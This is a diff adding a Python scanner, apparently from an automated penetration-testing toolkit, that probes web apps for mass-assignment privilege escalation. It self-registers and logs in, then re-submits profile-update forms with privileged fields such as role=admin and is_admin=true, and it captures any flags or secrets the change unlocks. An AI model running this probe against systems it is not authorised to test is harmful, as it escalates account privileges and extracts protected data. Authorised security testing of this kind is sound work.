@@ -1,0 +1,313 @@
+#!/usr/bin/env python3
+"""Mass-assignment on authenticated UPDATE endpoints (privilege escalation).
+
+mass_assign_probe covers create/register endpoints; this covers the other half —
+an *update/edit* endpoint that binds the whole body and lets an authenticated user
+set a privileged field the UI never exposes (``level``, ``role``, ``is_admin``,
+``is_premium`` …), escalating their own account. XBEN-005: a JWT-authed
+``POST /edit_profile/{id}`` writes a ``level`` flag with no ownership check, turning
+the account "premium" and revealing a premium-only listing that holds the flag.
+
+Generic and discovery-driven:
+  1. Obtain a session — self-register a fresh account, or use recon-detected creds
+     (apps without open registration). Capture the account's own object id from the
+     login redirect (e.g. Location: /company/5/jobs -> id 5).
+  2. Find update endpoints on the discovered surface (edit/update/profile/account/
+     settings, or a per-object id path); GET each to harvest the existing form
+     fields so required fields (e.g. name) are preserved.
+  3. Baseline-read the discovered surface and record any secret already visible.
+  4. Re-submit the harvested fields PLUS a battery of privileged fields.
+  5. Confirm on a real effect: the update response echoes an escalated field, or a
+     secret appears on the surface that was NOT visible before escalation
+     (privileged content unlocked). Capture the secret as proof.
+
+Only ever escalates the probe's own session/object. Bounded, in-scope only, never
+raises. Emits the shared {findings,trace} shape.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import secrets
+import sys
+import time
+from urllib.parse import urlparse, parse_qsl, urlencode, urlunparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-mass-update-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_INSECURE = False
+_SECRET_RE = re.compile(r"(?:flag|ctf|key|secret|token)\{[^}\r\n]{3,120}\}", re.IGNORECASE)
+# privileged field -> escalated value(s) to try (strings work for form + json)
+_PRIV_FIELDS = {
+    "level": "1", "role": "admin", "is_admin": "true", "isAdmin": "true",
+    "admin": "true", "is_premium": "true", "isPremium": "true", "premium": "true",
+    "is_staff": "true", "is_superuser": "true", "plan": "premium", "tier": "premium",
+    "vip": "true", "verified": "true", "approved": "true", "is_active": "true",
+}
+_UPDATE_HINT = re.compile(r"/(?:edit|update|profile|account|settings|edit_profile|"
+                          r"edit-profile|me|user|company)(?:/|$)", re.IGNORECASE)
+_INPUT_RE = re.compile(r"<(?:input|textarea|select)\b[^>]*?\bname=[\"']([^\"']+)[\"']"
+                       r"(?:[^>]*?\bvalue=[\"']([^\"']*)[\"'])?", re.IGNORECASE)
+_LOC_ID_RE = re.compile(r"/([A-Za-z0-9_-]+)/(\d{1,9})(?:/|$|\?)")
+_BEARER_KEYS = ("token", "access_token", "accessToken", "jwt", "auth_token",
+                "id_token", "session_token", "authToken")
+
+
+def _json(r):
+    try:
+        return r.json()
+    except Exception:
+        return {}
+
+
+def _find_token(obj):
+    if isinstance(obj, dict):
+        for k in _BEARER_KEYS:
+            v = obj.get(k)
+            if isinstance(v, str) and len(v) >= 16:
+                return v
+        for v in obj.values():
+            t = _find_token(v)
+            if t:
+                return t
+    return ""
+
+
+def _register_candidates(raw):
+    out = []
+    for u in (raw or "").split(","):
+        u = u.strip().rstrip("/")
+        if not u.lower().startswith(("http://", "https://")):
+            continue
+        for c in (u, f"{u}/register", f"{u}/signup", f"{u}/sign-up", f"{u}/users", f"{u}/create"):
+            if c not in out:
+                out.append(c)
+    return out
+
+
+def _form_rerender(text):
+    t = (text or "").lower()
+    return ('type="password"' in t or "type='password'" in t or "invalid" in t
+            or "incorrect" in t or "already exists" in t)
+
+
+def _register(sess, url, uname, email, pw):
+    body = {"username": uname, "name": uname, "email": email, "password": pw,
+            "confirm": pw, "confirm_password": pw, "password2": pw, "submit": "Register"}
+    for kw in ("json", "data"):
+        try:
+            r = sess.post(url, timeout=_TIMEOUT, allow_redirects=False, **{kw: body})
+        except Exception:
+            continue
+        if r.status_code == 201:
+            return True
+        if r.status_code in (302, 303) and "login" in r.headers.get("location", "").lower():
+            return True
+        if r.status_code == 200 and not _form_rerender(r.text):
+            return True
+    return False
+
+
+def _login_capture(sess, url, ident, pw):
+    """Log in (JSON or form). Returns (ok, own_id). Sets the session cookie/bearer on
+    `sess`; captures the own object id from a redirect Location when present."""
+    for kw in ("data", "json"):
+        for body in ({"username": ident, "password": pw},
+                     {"email": ident, "password": pw},
+                     {"username": ident, "password": pw, "grant_type": "password"}):
+            try:
+                r = sess.post(url, timeout=_TIMEOUT, allow_redirects=False, **{kw: body})
+            except Exception:
+                continue
+            if r.status_code not in (200, 201, 302, 303):
+                continue
+            own = ""
+            loc = r.headers.get("location", "")
+            m = _LOC_ID_RE.search(loc)
+            if m:
+                own = m.group(2)
+            tok = _find_token(_json(r))
+            if tok:
+                sess.headers["Authorization"] = f"Bearer {tok}"
+                return True, own
+            # cookie-based: requests Session already stored it; accept if it looks
+            # like a successful login (redirect or non-rerender 200).
+            if sess.cookies and (r.status_code in (302, 303) or not _form_rerender(r.text)):
+                return True, own
+    return False, ""
+
+
+def _sess():
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*"})
+    if _INSECURE:
+        s.verify = False
+    return s
+
+
+def _bootstrap(reg_raw, login_url, known_user, known_pass):
+    """Return (session, own_id) with an authenticated session, or (None,'')."""
+    if not login_url:
+        return None, ""
+    # fresh self-registered account first
+    u = "mu" + secrets.token_hex(5)
+    email, pw = f"{u}@test.local", f"Pass!{secrets.token_hex(4)}"
+    for cand in _register_candidates(reg_raw):
+        s = _sess()
+        if _register(s, cand, u, email, pw):
+            ok, own = _login_capture(s, login_url, u, pw)
+            if not ok:
+                ok, own = _login_capture(s, login_url, email, pw)
+            if ok:
+                return s, own
+    if known_user and known_pass:
+        s = _sess()
+        ok, own = _login_capture(s, login_url, known_user, known_pass)
+        if ok:
+            return s, own
+    return None, ""
+
+
+def _get(sess, url):
+    try:
+        return sess.get(url, timeout=_TIMEOUT, allow_redirects=False)
+    except Exception:
+        return None
+
+
+def _harvest_fields(sess, url):
+    r = _get(sess, url)
+    fields = {}
+    if r is not None and r.status_code == 200:
+        for name, val in _INPUT_RE.findall(r.text or ""):
+            if name.lower() not in ("csrf_token", "csrfmiddlewaretoken", "submit"):
+                fields[name] = val or "x"
+    return fields
+
+
+def _surface_secrets(sess, urls):
+    """Secrets currently visible across the surface (authed)."""
+    found = set()
+    for u in urls[:20]:
+        r = _get(sess, u)
+        if r is not None and r.status_code == 200:
+            for m in _SECRET_RE.findall(r.text or ""):
+                found.add(m)
+    return found
+
+
+def _templates_with_id(urls, host):
+    out = []
+    for u in urls:
+        p = urlparse(u)
+        if (p.hostname or "").lower() != host or not _UPDATE_HINT.search(p.path):
+            continue
+        segs = p.path.split("/")
+        idx = next((i for i, s in enumerate(segs) if s.isdigit() and len(s) <= 9), -1)
+        out.append((u, segs, idx))
+    return out[:10]
+
+
+def main() -> int:
+    global _INSECURE
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--register-url", default="")
+    ap.add_argument("--login-url", default="")
+    ap.add_argument("--login-user", default="")
+    ap.add_argument("--login-pass", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
+    host = (urlparse(args.target if "://" in args.target else "//" + args.target).hostname
+            or args.target).lower()
+    all_urls = [u.strip().split("#")[0] for u in args.urls.split(",")
+                if u.strip().lower().startswith(("http://", "https://"))
+                and (urlparse(u.strip()).hostname or "").lower() == host]
+
+    sess, own_id = _bootstrap(args.register_url, args.login_url,
+                              args.login_user, args.login_pass)
+    if sess is None:
+        print(json.dumps({"findings": [], "trace": [{"note": "no authenticated session"}]}))
+        return 0
+
+    findings, trace = [], []
+    # update endpoints: those matching an update hint; prefer our own id in the slot
+    upd = _templates_with_id(all_urls, host)
+    base_secrets = _surface_secrets(sess, all_urls)
+
+    for url, segs, idx in upd:
+        # Only ever escalate OUR OWN object: if the path carries an id and we know
+        # our own id, target that id exclusively (never a foreign account's id).
+        if idx >= 0:
+            if not own_id:
+                continue  # id-bearing update endpoint but we don't know our own id
+            ns = list(segs)
+            ns[idx] = own_id
+            p = urlparse(url)
+            target_urls = [urlunparse(p._replace(path="/".join(ns)))]
+        else:
+            target_urls = [url]
+        for turl in dict.fromkeys(target_urls):
+            fields = _harvest_fields(sess, turl)
+            body = dict(fields)
+            body.update(_PRIV_FIELDS)
+            echoed = None
+            for kw in ("data", "json"):
+                try:
+                    r = sess.post(turl, timeout=_TIMEOUT, allow_redirects=False, **{kw: body})
+                except Exception:
+                    continue
+                if r is None:
+                    continue
+                txt = r.text or ""
+                # (a) escalated field echoed back in the update response
+                for f, v in _PRIV_FIELDS.items():
+                    if re.search(rf"{re.escape(f)}[\"'=:>\s]{{1,4}}{re.escape(v)}", txt, re.IGNORECASE):
+                        echoed = f
+                        break
+                if r.status_code in (200, 201, 302, 303):
+                    break
+            # (b) did escalation unlock a secret not visible before?
+            new_secrets = _surface_secrets(sess, all_urls) - base_secrets
+            trace.append({"url": turl, "echoed": echoed, "new_secrets": len(new_secrets)})
+            if new_secrets:
+                sec = sorted(new_secrets)[0]
+                findings.append({
+                    "type": "mass_assignment", "severity": "critical", "url": turl,
+                    "param": "level/role/premium", "confirmed": True, "method": "POST",
+                    "request_body": json.dumps(body)[:300],
+                    "response": f"privileged content unlocked after escalation; secret: {sec}",
+                    "evidence": (f"POST to the update endpoint with attacker-set privileged "
+                                 f"field(s) unlocked content that was not visible before "
+                                 f"escalation — mass assignment / privilege escalation on an "
+                                 f"authenticated update endpoint; extracted: {sec}"),
+                    "secret": sec,
+                })
+                base_secrets |= new_secrets
+            elif echoed:
+                findings.append({
+                    "type": "mass_assignment", "severity": "high", "url": turl,
+                    "param": echoed, "confirmed": True, "method": "POST",
+                    "request_body": json.dumps(body)[:300],
+                    "response": f"update accepted and echoed escalated field {echoed}",
+                    "evidence": (f"an authenticated update endpoint accepted the attacker-set "
+                                 f"privileged field '{echoed}' the UI does not expose — mass "
+                                 f"assignment / privilege escalation"),
+                })
+
+    print(json.dumps({"findings": findings, "trace": trace[:20],
+                      "own_id": own_id, "update_endpoints": len(upd)}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
